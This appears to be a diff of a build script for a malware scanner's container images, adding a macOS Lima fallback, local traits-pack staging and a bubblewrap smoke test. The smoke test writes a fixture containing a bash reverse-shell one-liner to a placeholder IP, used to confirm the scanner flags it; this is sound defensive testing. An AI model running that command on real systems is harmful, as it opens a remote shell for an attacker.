@@ -81,15 +81,110 @@ else
 fi
 
 if [ "$FEED" = oss ]; then
-    OCI_TAG=${OCI_TAG:-docker.io/atomdrift/scan:$VERSION}
+    OCI_TAG=${OCI_TAG:-oci.atomdrift.org/scan:$VERSION}
     TRAITS_LICENSE=Apache-2.0
 else
-    OCI_TAG=${OCI_TAG:-docker.io/atomdrift/scan-zero-day:$VERSION}
+    OCI_TAG=${OCI_TAG:-oci.atomdrift.org/scanz:$VERSION}
     TRAITS_LICENSE=LicenseRef-Proprietary
 fi
 
 command -v melange >/dev/null 2>&1 || die "melange not found on PATH"
 command -v apko >/dev/null 2>&1 || die "apko not found on PATH"
+
+docker_available() {
+    case "$1" in
+        unix://*)
+            socket=${1#unix://}
+            [ -S "$socket" ] && curl -fsS --max-time 5 --noproxy '*' --unix-socket "$socket" \
+                http://localhost/_ping >/dev/null 2>&1
+            ;;
+        *)
+            command -v docker >/dev/null 2>&1 \
+                && docker --host "$1" info >/dev/null 2>&1
+            ;;
+    esac
+}
+
+lima_instance=atomscan-oci
+lima_work=""
+
+ensure_macos_docker() {
+    [ -z "$lima_work" ] || return 0
+    docker_host=${DOCKER_HOST:-}
+    if { [ -z "$docker_host" ] || [ -n "${DOCKER_CONTEXT:-}" ]; } \
+        && command -v docker >/dev/null 2>&1; then
+        docker_host=$(docker context inspect --format '{{.Endpoints.docker.Host}}' 2>/dev/null || true)
+    fi
+    docker_host=${docker_host:-unix:///var/run/docker.sock}
+    if docker_available "$docker_host"; then
+        export DOCKER_HOST="$docker_host"
+        return 0
+    fi
+
+    command -v limactl >/dev/null 2>&1 \
+        || die "Docker daemon unavailable. Install Lima to use the macOS fallback, or set MELANGE_RUNNER."
+    lima_share=$(getconf DARWIN_USER_TEMP_DIR)
+    lima_share=$(CDPATH='' cd -- "$lima_share" && pwd -P)/atomscan-oci-lima
+    mkdir -p "$lima_share"
+
+    # The Docker runner bind-mounts paths using their absolute host names.
+    # Share a dedicated workspace at the same path inside the VM.
+    log "Docker daemon unavailable. Using Lima instance $lima_instance."
+    if ! lima_dir=$(limactl list --format '{{.Dir}}' "$lima_instance" 2>/dev/null); then
+        set -- --mount-only="$lima_share:w"
+        if [ "$WOLFI_HOST_ARCH" = aarch64 ]; then
+            set -- "$@" --rosetta
+        fi
+        limactl start --tty=false --name="$lima_instance" "$@" "$SCRIPT_DIR/lima.yaml"
+        lima_dir=$(limactl list --format '{{.Dir}}' "$lima_instance")
+    else
+        limactl start --tty=false "$lima_instance"
+    fi
+    docker_host="unix://$lima_dir/sock/docker.sock"
+    attempts=5
+    until docker_available "$docker_host"; do
+        [ "$attempts" -gt 0 ] || die "Lima Docker socket is unavailable at ${docker_host#unix://}"
+        attempts=$((attempts - 1))
+        sleep 1
+    done
+    export DOCKER_HOST="$docker_host"
+    lima_work=$(mktemp -d "$lima_share/build.XXXXXXXX")
+}
+
+build_apk() {
+    build_yaml=$1
+    build_source=$2
+    build_cache="$CACHE_DIR/melange"
+    if [ "$HOST_OS" = Darwin ] && [ -z "${MELANGE_RUNNER:-}" ]; then
+        ensure_macos_docker
+        if [ -n "$lima_work" ]; then
+            # Both the workspace and the input cache can be mounted in the guest.
+            build_cache="$lima_share/cache"
+        fi
+    fi
+    set -- build "$build_yaml" \
+        --runner "$RUNNER" \
+        --source-dir "$build_source" \
+        --out-dir "$PKG_DIR" \
+        --apk-cache-dir "$CACHE_DIR/apk" \
+        --signing-key "$OCI_SIGNING_KEY" \
+        --cache-dir "$build_cache"
+
+    if [ -z "$lima_work" ]; then
+        env -u SCAN_TOKEN melange "$@" --arch "$ARCHS"
+        return
+    fi
+
+    # Keep concurrent Rust builds from competing for VM memory and avoid
+    # Melange test workspaces racing over the shared source directory.
+    build_ifs=$IFS
+    IFS=,
+    for build_arch in $ARCHS; do
+        IFS=$build_ifs
+        TMPDIR="$lima_work" env -u SCAN_TOKEN melange "$@" --arch "$build_arch"
+    done
+    IFS=$build_ifs
+}
 
 sha256_stdin() {
     if command -v sha256sum >/dev/null 2>&1; then
@@ -156,9 +251,20 @@ CACHE_DIR="$OCI_BUILD_DIR/cache"
 DATA_DIR="$OCI_BUILD_DIR/data"
 GEN_DIR="$OCI_BUILD_DIR/generated"
 WORK_TMP=$(mktemp -d "${TMPDIR:-/tmp}/atomscan-oci.XXXXXXXX")
-trap 'rm -rf "$WORK_TMP"' EXIT HUP INT TERM
+SMOKE_ROOTFS=""
+cleanup() {
+    if [ -n "$SMOKE_ROOTFS" ]; then
+        chmod -R u+w "$SMOKE_ROOTFS" 2>/dev/null || true
+        rm -rf "$SMOKE_ROOTFS"
+    fi
+    rm -rf "$WORK_TMP"
+    if [ -n "$lima_work" ]; then
+        rm -rf "$lima_work"
+    fi
+}
+trap cleanup EXIT HUP INT TERM
 
-mkdir -p "$PKG_DIR" "$STAMP_DIR" "$CACHE_DIR" "$DATA_DIR/xdg-data" "$DATA_DIR/xdg-cache" "$GEN_DIR"
+mkdir -p "$PKG_DIR" "$STAMP_DIR" "$CACHE_DIR" "$DATA_DIR/xdg-data" "$DATA_DIR/xdg-cache" "$GEN_DIR" "$OCI_BUILD_DIR/tmp"
 
 # --- Persistent melange signing key ------------------------------------------
 # Reusing one signing key keeps rebuilt/unchanged APK digests deterministic.
@@ -331,14 +437,7 @@ if [ "$prebuilt_ok" -eq 1 ]; then
         atomscan_yaml="$GEN_DIR/atomscan.melange.yaml"
         sed "s|@VERSION@|$VERSION|g" "$SCRIPT_DIR/atomscan-prebuilt.melange.yaml.in" >"$atomscan_yaml"
         prune_pkg_apks atomscan
-        melange build "$atomscan_yaml" \
-            --arch "$ARCHS" \
-            --runner "$RUNNER" \
-            --source-dir "$prebuilt_stage" \
-            --out-dir "$PKG_DIR" \
-            --apk-cache-dir "$CACHE_DIR/apk" \
-            --cache-dir "$CACHE_DIR/melange" \
-            --signing-key "$OCI_SIGNING_KEY"
+        build_apk "$atomscan_yaml" "$prebuilt_stage"
         printf '%s\n' "$atomscan_stamp" >"$STAMP_DIR/atomscan.stamp"
     else
         log "Reusing cached atomscan $VERSION APK ($ARCHS)"
@@ -371,14 +470,7 @@ else
             "$SCRIPT_DIR/atomscan.melange.yaml.in" >"$atomscan_yaml"
 
         prune_pkg_apks atomscan
-        melange build "$atomscan_yaml" \
-            --arch "$ARCHS" \
-            --runner "$RUNNER" \
-            --source-dir "$src_stage" \
-            --out-dir "$PKG_DIR" \
-            --apk-cache-dir "$CACHE_DIR/apk" \
-            --cache-dir "$CACHE_DIR/melange" \
-            --signing-key "$OCI_SIGNING_KEY"
+        build_apk "$atomscan_yaml" "$src_stage"
         printf '%s\n' "$atomscan_stamp" >"$STAMP_DIR/atomscan.stamp"
     else
         log "Reusing cached atomscan $VERSION APK ($ARCHS)"
@@ -433,30 +525,159 @@ esac
 # --- 3. Refresh rules/models/bloom/nsrl via atomscan rules update ------------
 # One persistent XDG_DATA_HOME shares models/bloom/nsrl across feeds while
 # keeping cleave/traits/<feed> isolated per feed.
-log "Refreshing $FEED rules, models, bloom, and NSRL via $HOST_ATOMSCAN"
 empty_home="$WORK_TMP/empty-home"
 mkdir -p "$empty_home"
-
-if [ "$FEED" = zero-day ] && [ -z "${SCAN_TOKEN:-}" ]; then
-    die "SCAN_TOKEN must be set to stage the zero-day feed"
+if [ "$HOST_OS" = Darwin ]; then
+    # macOS uses Library paths under HOME instead of XDG for application data.
+    mkdir -p "$empty_home/Library"
+    ln -s "$DATA_DIR/xdg-data" "$empty_home/Library/Application Support"
+    ln -s "$DATA_DIR/xdg-cache" "$empty_home/Library/Caches"
 fi
-
-env \
-    HOME="$empty_home" \
-    XDG_DATA_HOME="$DATA_DIR/xdg-data" \
-    XDG_CACHE_HOME="$DATA_DIR/xdg-cache" \
-    SCAN_FEED="$FEED" \
-    SCAN_NO_UPDATE_CHECK=1 \
-    SCAN_TOKEN="${SCAN_TOKEN:-}" \
-    "$HOST_ATOMSCAN" --feed "$FEED" rules update
-
-# Scrub token immediately so it can never reach melange, apko, or packaged files.
-unset SCAN_TOKEN
 
 MODELS_SRC="$DATA_DIR/xdg-data/atomdrift/scan/models/azoth"
 BLOOM_SRC="$DATA_DIR/xdg-data/atomdrift/scan/bloom"
 NSRL_SRC="$DATA_DIR/xdg-data/atomdrift/scan/nsrl-modern"
 TRAITS_SRC="$DATA_DIR/xdg-data/atomdrift/cleave/rules-$FEED"
+
+if [ -n "${OCI_TRAITS_DIST:-}" ]; then
+    # Pulsar already built and verified the traits manifest + packs locally:
+    # refresh public models/bloom/NSRL via the anonymous OSS feed, then stage
+    # rules-$FEED straight from $OCI_TRAITS_DIST/versions.toml with no token.
+    log "Refreshing public models, bloom, and NSRL via $HOST_ATOMSCAN"
+    env \
+        HOME="$empty_home" \
+        XDG_DATA_HOME="$DATA_DIR/xdg-data" \
+        XDG_CACHE_HOME="$DATA_DIR/xdg-cache" \
+        SCAN_FEED=oss \
+        SCAN_NO_UPDATE_CHECK=1 \
+        "$HOST_ATOMSCAN" --feed oss rules update
+
+    log "Staging $FEED traits locally from $OCI_TRAITS_DIST"
+    probe_file="$WORK_TMP/traits-probe.sh"
+    printf '#!/bin/sh\necho ok\n' >"$probe_file"
+    python3 - "$OCI_TRAITS_DIST" "$TRAITS_SRC" "$VERSION" "$FEED" "$HOST_ATOMSCAN" "$empty_home" "$DATA_DIR" "$probe_file" <<'PY'
+import hashlib, os, pathlib, shutil, subprocess, sys, tomllib
+
+dist = pathlib.Path(sys.argv[1])
+dest = pathlib.Path(sys.argv[2])
+version = sys.argv[3]
+feed = sys.argv[4]
+atomscan = sys.argv[5]
+empty_home = sys.argv[6]
+data_dir = sys.argv[7]
+probe_file = sys.argv[8]
+
+manifest_path = dist / "versions.toml"
+if not manifest_path.is_file():
+    raise SystemExit(f"oci-build: OCI_TRAITS_DIST missing {manifest_path}")
+
+manifest = tomllib.loads(manifest_path.read_text())
+stable = manifest.get("stable") or {}
+vkey = f"v{version}"
+if vkey in stable:
+    art_key = stable[vkey]
+    source_label = f"stable:{vkey}"
+else:
+    art_key = manifest.get("latest")
+    source_label = "latest"
+
+artifacts = manifest.get("artifacts") or {}
+art = artifacts.get(art_key)
+if not isinstance(art, dict):
+    raise SystemExit(f"oci-build: artifact {art_key!r} not found in {manifest_path}")
+
+commit = art["commit"]
+date = art["date"]
+
+def resolve_rel(rel):
+    # Pulsar writes dist/versions.toml with artifactPrefix "traits/", while
+    # files live directly in dist/ or under dist/traits/.
+    cand = dist / rel
+    if cand.is_file():
+        return cand
+    base = dist / pathlib.PurePosixPath(rel).name
+    if base.is_file():
+        return base
+    raise SystemExit(f"oci-build: missing traits pack {rel} under {dist}")
+
+def check_sha(path, want):
+    if not want:
+        return
+    h = hashlib.sha256()
+    with path.open("rb") as fh:
+        for chunk in iter(lambda: fh.read(1 << 20), b""):
+            h.update(chunk)
+    got = h.hexdigest()
+    if got != want:
+        raise SystemExit(f"oci-build: sha256 mismatch for {path}: got {got}, want {want}")
+
+sidecar = (
+    f'commit = "{commit}"\n'
+    f'date = "{date}"\n'
+    f'source = "{source_label}"\n'
+    f'version = "{version}"\n'
+)
+
+def install_pack(pack_path, target_name):
+    if dest.exists():
+        shutil.rmtree(dest)
+    dest.mkdir(parents=True, exist_ok=True)
+    shutil.copy2(pack_path, dest / target_name)
+    (dest / ".cleave-rules.toml").write_text(sidecar)
+
+probe_env = {
+    "PATH": os.environ.get("PATH", "/usr/bin:/bin"),
+    "HOME": empty_home,
+    "XDG_DATA_HOME": f"{data_dir}/xdg-data",
+    "XDG_CACHE_HOME": f"{data_dir}/xdg-cache",
+    "SCAN_FEED": feed,
+    "SCAN_NO_UPDATE_CHECK": "1",
+}
+
+compiled_list = sorted(art.get("compiled") or [], key=lambda c: c.get("version", 0), reverse=True)
+installed = False
+for c in compiled_list:
+    pack = resolve_rel(c["file"])
+    check_sha(pack, c.get("sha256", ""))
+    install_pack(pack, "rules.compiled")
+    rc = subprocess.run(
+        [atomscan, "--offline", "--feed", feed, probe_file],
+        env=probe_env,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+    ).returncode
+    if rc == 0:
+        print(f"  staged compiled traits ({pack.name}, commit={commit[:10]}, date={date})")
+        installed = True
+        break
+
+if not installed:
+    src_rel = art.get("source")
+    if not src_rel:
+        raise SystemExit(f"oci-build: no compatible compiled or source pack for {art_key} in {manifest_path}")
+    src_pack = resolve_rel(src_rel)
+    check_sha(src_pack, art.get("source_sha256", ""))
+    install_pack(src_pack, "rules.source")
+    print(f"  staged source traits ({src_pack.name}, commit={commit[:10]}, date={date})")
+PY
+else
+    log "Refreshing $FEED rules, models, bloom, and NSRL via $HOST_ATOMSCAN"
+    if [ "$FEED" = zero-day ] && [ -z "${SCAN_TOKEN:-}" ]; then
+        die "SCAN_TOKEN must be set to stage the zero-day feed (or set OCI_TRAITS_DIST)"
+    fi
+
+    env \
+        HOME="$empty_home" \
+        XDG_DATA_HOME="$DATA_DIR/xdg-data" \
+        XDG_CACHE_HOME="$DATA_DIR/xdg-cache" \
+        SCAN_FEED="$FEED" \
+        SCAN_NO_UPDATE_CHECK=1 \
+        SCAN_TOKEN="${SCAN_TOKEN:-}" \
+        "$HOST_ATOMSCAN" --feed "$FEED" rules update
+fi
+
+# Scrub token immediately so it can never reach melange, apko, or packaged files.
+unset SCAN_TOKEN
 
 [ -f "$MODELS_SRC/.scan-models.toml" ] || die "models not installed at $MODELS_SRC"
 [ -f "$BLOOM_SRC/bloom.toml" ] || die "bloom filters not installed at $BLOOM_SRC"
@@ -494,14 +715,7 @@ build_data_apk() {
         "$SCRIPT_DIR/data.melange.yaml.in" >"$pkg_yaml"
 
     prune_pkg_apks "$pkg_name"
-    melange build "$pkg_yaml" \
-        --arch "$ARCHS" \
-        --runner "$RUNNER" \
-        --source-dir "$stage_dir" \
-        --out-dir "$PKG_DIR" \
-        --apk-cache-dir "$CACHE_DIR/apk" \
-        --cache-dir "$CACHE_DIR/melange" \
-        --signing-key "$OCI_SIGNING_KEY"
+    build_apk "$pkg_yaml" "$stage_dir"
     printf '%s\n' "$stamp_val" >"$STAMP_DIR/${pkg_name}.stamp"
 }
 
@@ -734,34 +948,176 @@ else:
 PY
 fi
 
-# --- 7. Optional runtime smoke test (offline CLI on read-only rootfs) --------
-if [ "$RUN_SMOKE" -eq 1 ]; then
-    runtime=""
-    if command -v docker >/dev/null 2>&1 && docker info >/dev/null 2>&1; then
-        runtime=docker
-    elif command -v podman >/dev/null 2>&1; then
-        runtime=podman
-    fi
-    if [ -z "$runtime" ]; then
-        log "Skipping runtime smoke test (neither docker nor podman is running)"
-    elif [ "$MODE" != host ]; then
-        log "Skipping runtime smoke test (pass --mode host for local docker/podman load)"
+# --- 7. Pre-push runtime smoke test (offline CLI on read-only rootfs) --------
+# Runs via rootless bubblewrap (bwrap) on Linux for BOTH multi-arch OCI layouts
+# and host tarballs (no dockerd needed on pulsar), or via docker/lima/podman on
+# hosts without bwrap. Fails closed when --smoke is requested.
+smoke_docker() {
+    if [ -n "$lima_work" ]; then
+        limactl shell --tty=false --workdir / "$lima_instance" sudo docker "$@"
     else
-        log "Running offline container smoke test via $runtime"
-        loaded=$("$runtime" load -i "$OUT" | awk '/Loaded image:/{print $3; exit}')
-        [ -n "$loaded" ] || loaded=$OCI_TAG
+        docker "$@"
+    fi
+}
 
-        "$runtime" run --rm --network=none "$loaded" --version
-        rules_out=$("$runtime" run --rm --network=none "$loaded" rules list)
-        printf '%s\n' "$rules_out"
-        printf '%s\n' "$rules_out" | grep -q "not installed" \
-            && die "smoke test failed: one or more rule sources are not installed"
+check_smoke_rules() {
+    rules_text=$1
+    printf '%s\n' "$rules_text"
+    for src in "^\*[[:space:]]+${FEED}[[:space:]]" "^[[:space:]]*models[[:space:]]" "^[[:space:]]*blooms[[:space:]]" "^[[:space:]]*nsrl[[:space:]]"; do
+        line=$(printf '%s\n' "$rules_text" | grep -E "$src" || true)
+        [ -n "$line" ] || die "smoke test failed: missing rule source matching '$src'"
+        case "$line" in
+            *"not installed"*) die "smoke test failed: rule source not installed ($line)" ;;
+        esac
+    done
+}
 
-        # Verify offline clean scan returns exit 0 on a read-only rootfs and
-        # reports zero missing external unpacker tools (upx, 7z, innoextract).
+if [ "$RUN_SMOKE" -eq 1 ]; then
+    if [ "$HOST_OS" = Linux ] && command -v bwrap >/dev/null 2>&1; then
+        log "Running offline pre-push smoke test via bubblewrap ($WOLFI_HOST_ARCH)"
+        SMOKE_ROOTFS=$(mktemp -d "$OCI_BUILD_DIR/tmp/smoke-rootfs.XXXXXXXX")
+
+        # Extract host-arch layers in order into $SMOKE_ROOTFS (handling usrmerge symlinks).
+        python3 - "$verify_target" "$MODE" "$WOLFI_HOST_ARCH" "$SMOKE_ROOTFS" <<'PY'
+import json, pathlib, subprocess, sys, tarfile
+
+target, mode, wolfi_arch, rootfs = pathlib.Path(sys.argv[1]), sys.argv[2], sys.argv[3], pathlib.Path(sys.argv[4])
+oci_arch = {"x86_64": "amd64", "aarch64": "arm64"}[wolfi_arch]
+
+def apply_layer_tar(tar_path):
+    # Exclude device nodes (`dev/*`): unprivileged tar cannot mknod, and bwrap
+    # mounts a fresh `--dev /dev` inside the sandbox anyway.
+    subprocess.run(
+        [
+            "tar",
+            "--no-same-owner",
+            "--keep-directory-symlink",
+            "--exclude=dev/*",
+            "--exclude=./dev/*",
+            "-xf",
+            str(tar_path),
+            "-C",
+            str(rootfs),
+        ],
+        check=True,
+    )
+
+if mode == "multi":
+    index = json.loads((target / "index.json").read_text())
+    layer_paths = None
+    for desc in index.get("manifests", []):
+        digest = desc["digest"].split(":", 1)[1]
+        data = json.loads((target / "blobs/sha256" / digest).read_text())
+        manifests = data.get("manifests", [desc])
+        for m in manifests:
+            if m.get("platform", {}).get("architecture") == oci_arch:
+                mdigest = m["digest"].split(":", 1)[1]
+                manifest = json.loads((target / "blobs/sha256" / mdigest).read_text())
+                layer_paths = [target / "blobs/sha256" / l["digest"].split(":", 1)[1] for l in manifest["layers"]]
+                break
+        if layer_paths:
+            break
+    if not layer_paths:
+        raise SystemExit(f"FAIL: no linux/{oci_arch} manifest found for smoke test")
+    for lp in layer_paths:
+        apply_layer_tar(lp)
+else:
+    extract_tmp = rootfs.parent / (rootfs.name + "-docker")
+    extract_tmp.mkdir(parents=True, exist_ok=True)
+    try:
+        with tarfile.open(target, "r:*") as outer:
+            manifest = json.loads(outer.extractfile("manifest.json").read())[0]
+            for layer_name in manifest["Layers"]:
+                outer.extract(layer_name, path=extract_tmp)
+                apply_layer_tar(extract_tmp / layer_name)
+    finally:
+        subprocess.run(["rm", "-rf", str(extract_tmp)], check=False)
+PY
+
         smoke_dir="$WORK_TMP/smoke-input"
         mkdir -p "$smoke_dir"
         printf '#!/bin/sh\necho hello\n' >"$smoke_dir/clean.sh"
+        printf 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1\n' >"$smoke_dir/hostile.sh"
+
+        bwrap_scan() {
+            bwrap \
+                --ro-bind "$SMOKE_ROOTFS" / \
+                --dev /dev \
+                --proc /proc \
+                --tmpfs /tmp \
+                --tmpfs /var/cache/atomdrift \
+                --ro-bind "$smoke_dir" /tmp/scan \
+                --unshare-net \
+                --clearenv \
+                --setenv HOME /home/nonroot \
+                --setenv XDG_DATA_HOME /var/lib/atomdrift \
+                --setenv XDG_CACHE_HOME /var/cache/atomdrift \
+                --setenv SCAN_FEED "$FEED" \
+                --setenv SCAN_NO_UPDATE_CHECK 1 \
+                --setenv PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin \
+                /usr/bin/atomscan "$@"
+        }
+
+        got_img_ver=$(bwrap_scan --version)
+        printf '%s\n' "$got_img_ver"
+        case "$got_img_ver" in
+            *"$VERSION"*) ;;
+            *) die "smoke test failed: image reported '$got_img_ver', expected $VERSION" ;;
+        esac
+
+        rules_out=$(bwrap_scan rules list)
+        check_smoke_rules "$rules_out"
+
+        smoke_stderr="$WORK_TMP/smoke.stderr"
+        bwrap_scan --offline /tmp/scan/clean.sh 2>"$smoke_stderr"
+        if grep -q "required analysis tool not found" "$smoke_stderr"; then
+            cat "$smoke_stderr" >&2
+            die "smoke test failed: atomscan reported missing analysis tools"
+        fi
+
+        hostile_rc=0
+        bwrap_scan --offline /tmp/scan/hostile.sh >/dev/null 2>"$smoke_stderr" || hostile_rc=$?
+        case "$hostile_rc" in
+            1|2) ;;
+            *)
+                cat "$smoke_stderr" >&2
+                die "smoke test failed: hostile fixture exited $hostile_rc (expected 1 hostile or 2 suspicious)"
+                ;;
+        esac
+        log "Offline bubblewrap smoke test passed (benign=0, hostile=$hostile_rc, tools=ok, rules=loaded)"
+    else
+        if [ "$MODE" = host ] && [ "$HOST_OS" = Darwin ] && [ -z "${MELANGE_RUNNER:-}" ] \
+            && command -v limactl >/dev/null 2>&1; then
+            ensure_macos_docker
+        fi
+        runtime=""
+        if [ -n "$lima_work" ] || { command -v docker >/dev/null 2>&1 && docker info >/dev/null 2>&1; }; then
+            runtime=smoke_docker
+        elif command -v podman >/dev/null 2>&1; then
+            runtime=podman
+        fi
+        if [ -z "$runtime" ] || [ "$MODE" != host ]; then
+            die "smoke test requested (--smoke) but neither Linux bwrap nor local docker/podman (with --mode host) is available (pass OCI_SMOKE=0 to skip)"
+        fi
+        log "Running offline container smoke test"
+        load_out=$("$runtime" load <"$OUT")
+        loaded=$(printf '%s\n' "$load_out" | awk '/Loaded image:/{print $3; exit}')
+        [ -n "$loaded" ] || loaded=$OCI_TAG
+
+        got_img_ver=$("$runtime" run --rm --network=none "$loaded" --version)
+        printf '%s\n' "$got_img_ver"
+        case "$got_img_ver" in
+            *"$VERSION"*) ;;
+            *) die "smoke test failed: image reported '$got_img_ver', expected $VERSION" ;;
+        esac
+
+        rules_out=$("$runtime" run --rm --network=none "$loaded" rules list)
+        check_smoke_rules "$rules_out"
+
+        smoke_dir="${lima_work:-$WORK_TMP}/smoke-input"
+        mkdir -p "$smoke_dir"
+        printf '#!/bin/sh\necho hello\n' >"$smoke_dir/clean.sh"
+        printf 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1\n' >"$smoke_dir/hostile.sh"
         smoke_stderr="$WORK_TMP/smoke.stderr"
         "$runtime" run --rm --network=none --read-only \
             --tmpfs /tmp --tmpfs /var/cache/atomdrift \
@@ -771,7 +1127,20 @@ if [ "$RUN_SMOKE" -eq 1 ]; then
             cat "$smoke_stderr" >&2
             die "smoke test failed: atomscan reported missing analysis tools"
         fi
-        log "Offline smoke test passed"
+
+        hostile_rc=0
+        "$runtime" run --rm --network=none --read-only \
+            --tmpfs /tmp --tmpfs /var/cache/atomdrift \
+            -v "$smoke_dir:/scan:ro" \
+            "$loaded" --offline /scan/hostile.sh >/dev/null 2>"$smoke_stderr" || hostile_rc=$?
+        case "$hostile_rc" in
+            1|2) ;;
+            *)
+                cat "$smoke_stderr" >&2
+                die "smoke test failed: hostile fixture exited $hostile_rc (expected 1 hostile or 2 suspicious)"
+                ;;
+        esac
+        log "Offline smoke test passed (benign=0, hostile=$hostile_rc, tools=ok, rules=loaded)"
     fi
 fi
 
